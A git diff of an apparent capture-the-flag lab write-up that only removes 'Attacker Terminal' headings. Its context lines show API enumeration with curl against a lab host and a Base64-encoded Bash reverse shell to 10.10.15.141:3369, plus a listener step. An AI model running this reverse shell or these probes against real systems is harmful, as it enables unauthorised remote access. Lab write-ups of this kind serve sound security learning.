@@ -20,7 +20,7 @@
 
 First, scan the target to identify open ports and running services.
 
-**Attacker Terminal – iamwhoiam@stp369**
+
 
 ```bash
 ┌─[iamwhoiam@stp369]─[~]
@@ -40,7 +40,7 @@ The HTTP service is running Uvicorn, suggesting that the application is built us
 
 Check the HTTP response.
 ![](images/4.png)
-**Attacker Terminal – iamwhoiam@stp369**
+
 
 ```bash
 ┌─[iamwhoiam@stp369]─[~]
@@ -61,7 +61,7 @@ This indicates that the target is a backend API rather than a traditional websit
 
 Enumerate available directories.
 
-**Attacker Terminal – iamwhoiam@stp369**
+
 ![](images/3.png)
 ```bash
 ┌─[iamwhoiam@stp369]─[~]
@@ -85,7 +85,7 @@ The `/api` endpoint is accessible, while `/docs` requires authentication.
 
 Check the `/api` endpoint.
 
-**Attacker Terminal – iamwhoiam@stp369**
+
 ![](images/5.png)
 ```bash
 ┌─[iamwhoiam@stp369]─[/usr/share/wordlists/seclists]
@@ -104,7 +104,7 @@ Response:
 
 Now enumerate the version endpoint.
 
-**Attacker Terminal – iamwhoiam@stp369**
+
 
 ```bash
 ┌─[iamwhoiam@stp369]─[/usr/share/wordlists/seclists]
@@ -131,7 +131,7 @@ We discovered two API categories:
 
 Check the admin endpoint.
 
-**Attacker Terminal – iamwhoiam@stp369**
+
 
 ```bash
 ┌─[iamwhoiam@stp369]─[/usr/share/wordlists/seclists]
@@ -152,7 +152,7 @@ The admin endpoint requires authentication.
 
 Check the user endpoint.
 
-**Attacker Terminal – iamwhoiam@stp369**
+
 ![](images/6.png)
 ```bash
 ┌─[iamwhoiam@stp369]─[/usr/share/wordlists/seclists]
@@ -169,7 +169,7 @@ Response:
 
 Try passing a string as the user ID.
 
-**Attacker Terminal – iamwhoiam@stp369**
+
 ```bash
 ┌─[iamwhoiam@stp369]─[/usr/share/wordlists/seclists]
 └──╼ $curl -s http://10.129.227.148/api/v1/user/a | jq
@@ -193,7 +193,7 @@ The error reveals that the API expects an integer as the `user_id` parameter.
 
 Try user ID `1`.
 
-**Attacker Terminal – iamwhoiam@stp369**
+
 
 ```bash
 ┌─[iamwhoiam@stp369]─[/usr/share/wordlists/seclists]
@@ -491,7 +491,7 @@ Port:        3369
 
 Prepare a Bash reverse shell and encode it using Base64.
 
-**Attacker Terminal – iamwhoiam@stp369**
+
 ![](images/28.png)
 ```bash
 ┌─[iamwhoiam@stp369]─[~]
@@ -513,7 +513,7 @@ YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNS4xNDEvMzM2OSAwPiYxCg==
 
 On the attacking machine, start a listener.
 
-**Attacker Terminal – iamwhoiam@stp369**
+
 ![](images/31.png)
 ```bash
 ┌─[iamwhoiam@stp369]─[~]
